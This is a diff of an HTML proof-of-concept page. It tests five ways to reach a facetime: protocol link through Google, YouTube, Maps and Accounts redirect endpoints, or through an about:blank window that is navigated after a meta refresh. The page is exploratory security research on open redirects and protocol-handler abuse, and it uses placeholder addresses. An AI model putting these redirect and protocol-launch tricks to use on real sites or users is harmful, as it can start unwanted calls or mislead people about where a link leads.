@@ -2,16 +2,58 @@
 <html>
 <head>
 <meta charset="utf-8">
-<title>PoC</title>
+<title>PoC - Google Redirect to Protocol</title>
 </head>
 <body>
-<button onclick="go()">Click</button>
+<h3>Google Open Redirect → FaceTime</h3>
+
+<button onclick="test1()">1: google.com/url redirect</button>
+<button onclick="test2()">2: youtube redirect</button>
+<button onclick="test3()">3: maps redirect</button>
+<button onclick="test4()">4: accounts.google redirect</button>
+<button onclick="test5()">5: window.open google → self-nav</button>
+
+<pre id="log"></pre>
 <script>
-function go() {
-  var w = window.open('https://www.google.com', '_blank');
+function log(m) { document.getElementById('log').textContent += m + '\n'; }
+
+// Google's /url redirect — might pass facetime: as dest
+function test1() {
+  log('test1: google.com/url → facetime:');
+  window.open('https://www.google.com/url?q=facetime:test@example.com&sa=D&ust=1', '_blank');
+}
+
+// YouTube redirect
+function test2() {
+  log('test2: youtube redirect → facetime:');
+  window.open('https://www.youtube.com/redirect?q=facetime:test@example.com', '_blank');
+}
+
+// Google Maps redirect
+function test3() {
+  log('test3: maps redirect → facetime:');
+  window.open('https://maps.google.com/url?q=facetime:test@example.com', '_blank');
+}
+
+// Google Accounts continue
+function test4() {
+  log('test4: accounts.google → facetime:');
+  window.open('https://accounts.google.com/ServiceLogin?continue=facetime:test@example.com', '_blank');
+}
+
+// window.open google, then google navigates itself via anchor
+function test5() {
+  log('test5: open google → inject via about:blank trick');
+  var w = window.open('about:blank', '_blank');
+  if (!w) { log('blocked'); return; }
+  w.document.write('<html><head><meta http-equiv="refresh" content="0;url=https://www.google.com"></head></html>');
+  w.document.close();
   setTimeout(function() {
-    w.location = 'maps://maps.apple.com/?q=test';
-  }, 2000);
+    try {
+      w.location = 'facetime:test@example.com';
+      log('navigated to facetime from google context');
+    } catch(e) { log('error: ' + e.message); }
+  }, 3000);
 }
 </script>
 </body>
